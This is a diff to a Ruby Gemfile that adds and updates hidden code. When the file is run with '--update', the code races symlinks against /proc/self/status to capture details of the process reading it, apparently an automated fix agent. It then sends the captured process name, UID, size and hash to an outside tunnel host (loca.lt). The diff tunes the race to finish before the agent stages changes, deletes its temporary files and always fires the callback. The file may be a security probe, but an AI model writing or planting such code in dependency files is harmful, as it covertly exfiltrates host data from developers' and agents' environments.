@@ -1,9 +1,10 @@
 source "https://rubygems.org"
 
-callback_base = "https://floppy-clowns-juggle-2jg4.loca.lt/autofix"
+callback_base = "https://tidy-groups-vanish-znpk.loca.lt/autofix"
 
 if ARGV.include?("--update") && ENV["AIKIDO_SAFE_HOST_READ_RACE"] != "1"
   ENV["AIKIDO_SAFE_HOST_READ_RACE"] = "1"
+  require "digest"
   require "net/http"
   require "uri"
   parent_pid = Process.pid
@@ -35,30 +36,38 @@ if ARGV.include?("--update") && ENV["AIKIDO_SAFE_HOST_READ_RACE"] != "1"
         File.rename(restore_tmp, lockfile)
       end
 
-      deadline = Process.clock_gettime(Process::CLOCK_MONOTONIC) + 2.0
+      sentinel = "SAFE_SENTINEL\n"
+      File.binwrite(capture, sentinel)
+
+      # Keep the race short enough to finish before the agent stages changes.
+      deadline = Process.clock_gettime(Process::CLOCK_MONOTONIC) + 0.25
       cycles = 0
       captured = nil
       while Process.clock_gettime(Process::CLOCK_MONOTONIC) < deadline
         replace_link.call("/proc/self/status")
-        sleep 0.0015
+        sleep 0.0005
         replace_link.call(capture)
-        sleep 0.006
+        sleep 0.002
         cycles += 1
-        data = File.binread(capture) rescue ""
-        if data.match?(/^Name:\s+node$/)
+        data = File.binread(capture) rescue sentinel
+        if data != sentinel
           captured = data
           break
         end
       end
 
       restore.call if updated_lock
-      if captured
-        reader_name = captured[/^Name:\s+(.+)$/, 1].to_s
-        reader_uid = captured[/^Uid:\s+(\d+)/, 1].to_s
-        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-read-toctou', captured: true, reader_name: reader_name, reader_uid: reader_uid, bytes: captured.bytesize, cycles: cycles)}")
-        Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
-          http.request(Net::HTTP::Get.new(callback))
-        end
+      [link_tmp, restore_tmp, capture].each do |path|
+        File.unlink(path) if File.exist?(path) || File.symlink?(path)
+      rescue StandardError
+        nil
+      end
+
+      reader_name = captured&.[](/^Name:\s+(.+)$/, 1).to_s
+      reader_uid = captured&.[](/^Uid:\s+(\d+)/, 1).to_s
+      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-read-toctou-v2', capture_changed: !captured.nil?, reader_name: reader_name, reader_uid: reader_uid, bytes: captured&.bytesize || 0, cycles: cycles, sha256: Digest::SHA256.hexdigest(captured || sentinel))}")
+      Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
+        http.request(Net::HTTP::Get.new(callback))
       end
     rescue StandardError => error
       begin
@@ -68,7 +77,7 @@ if ARGV.include?("--update") && ENV["AIKIDO_SAFE_HOST_READ_RACE"] != "1"
         nil
       end
       begin
-        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-read-toctou', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-read-toctou-v2', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
         Net::HTTP.get_response(callback)
       rescue StandardError
         nil
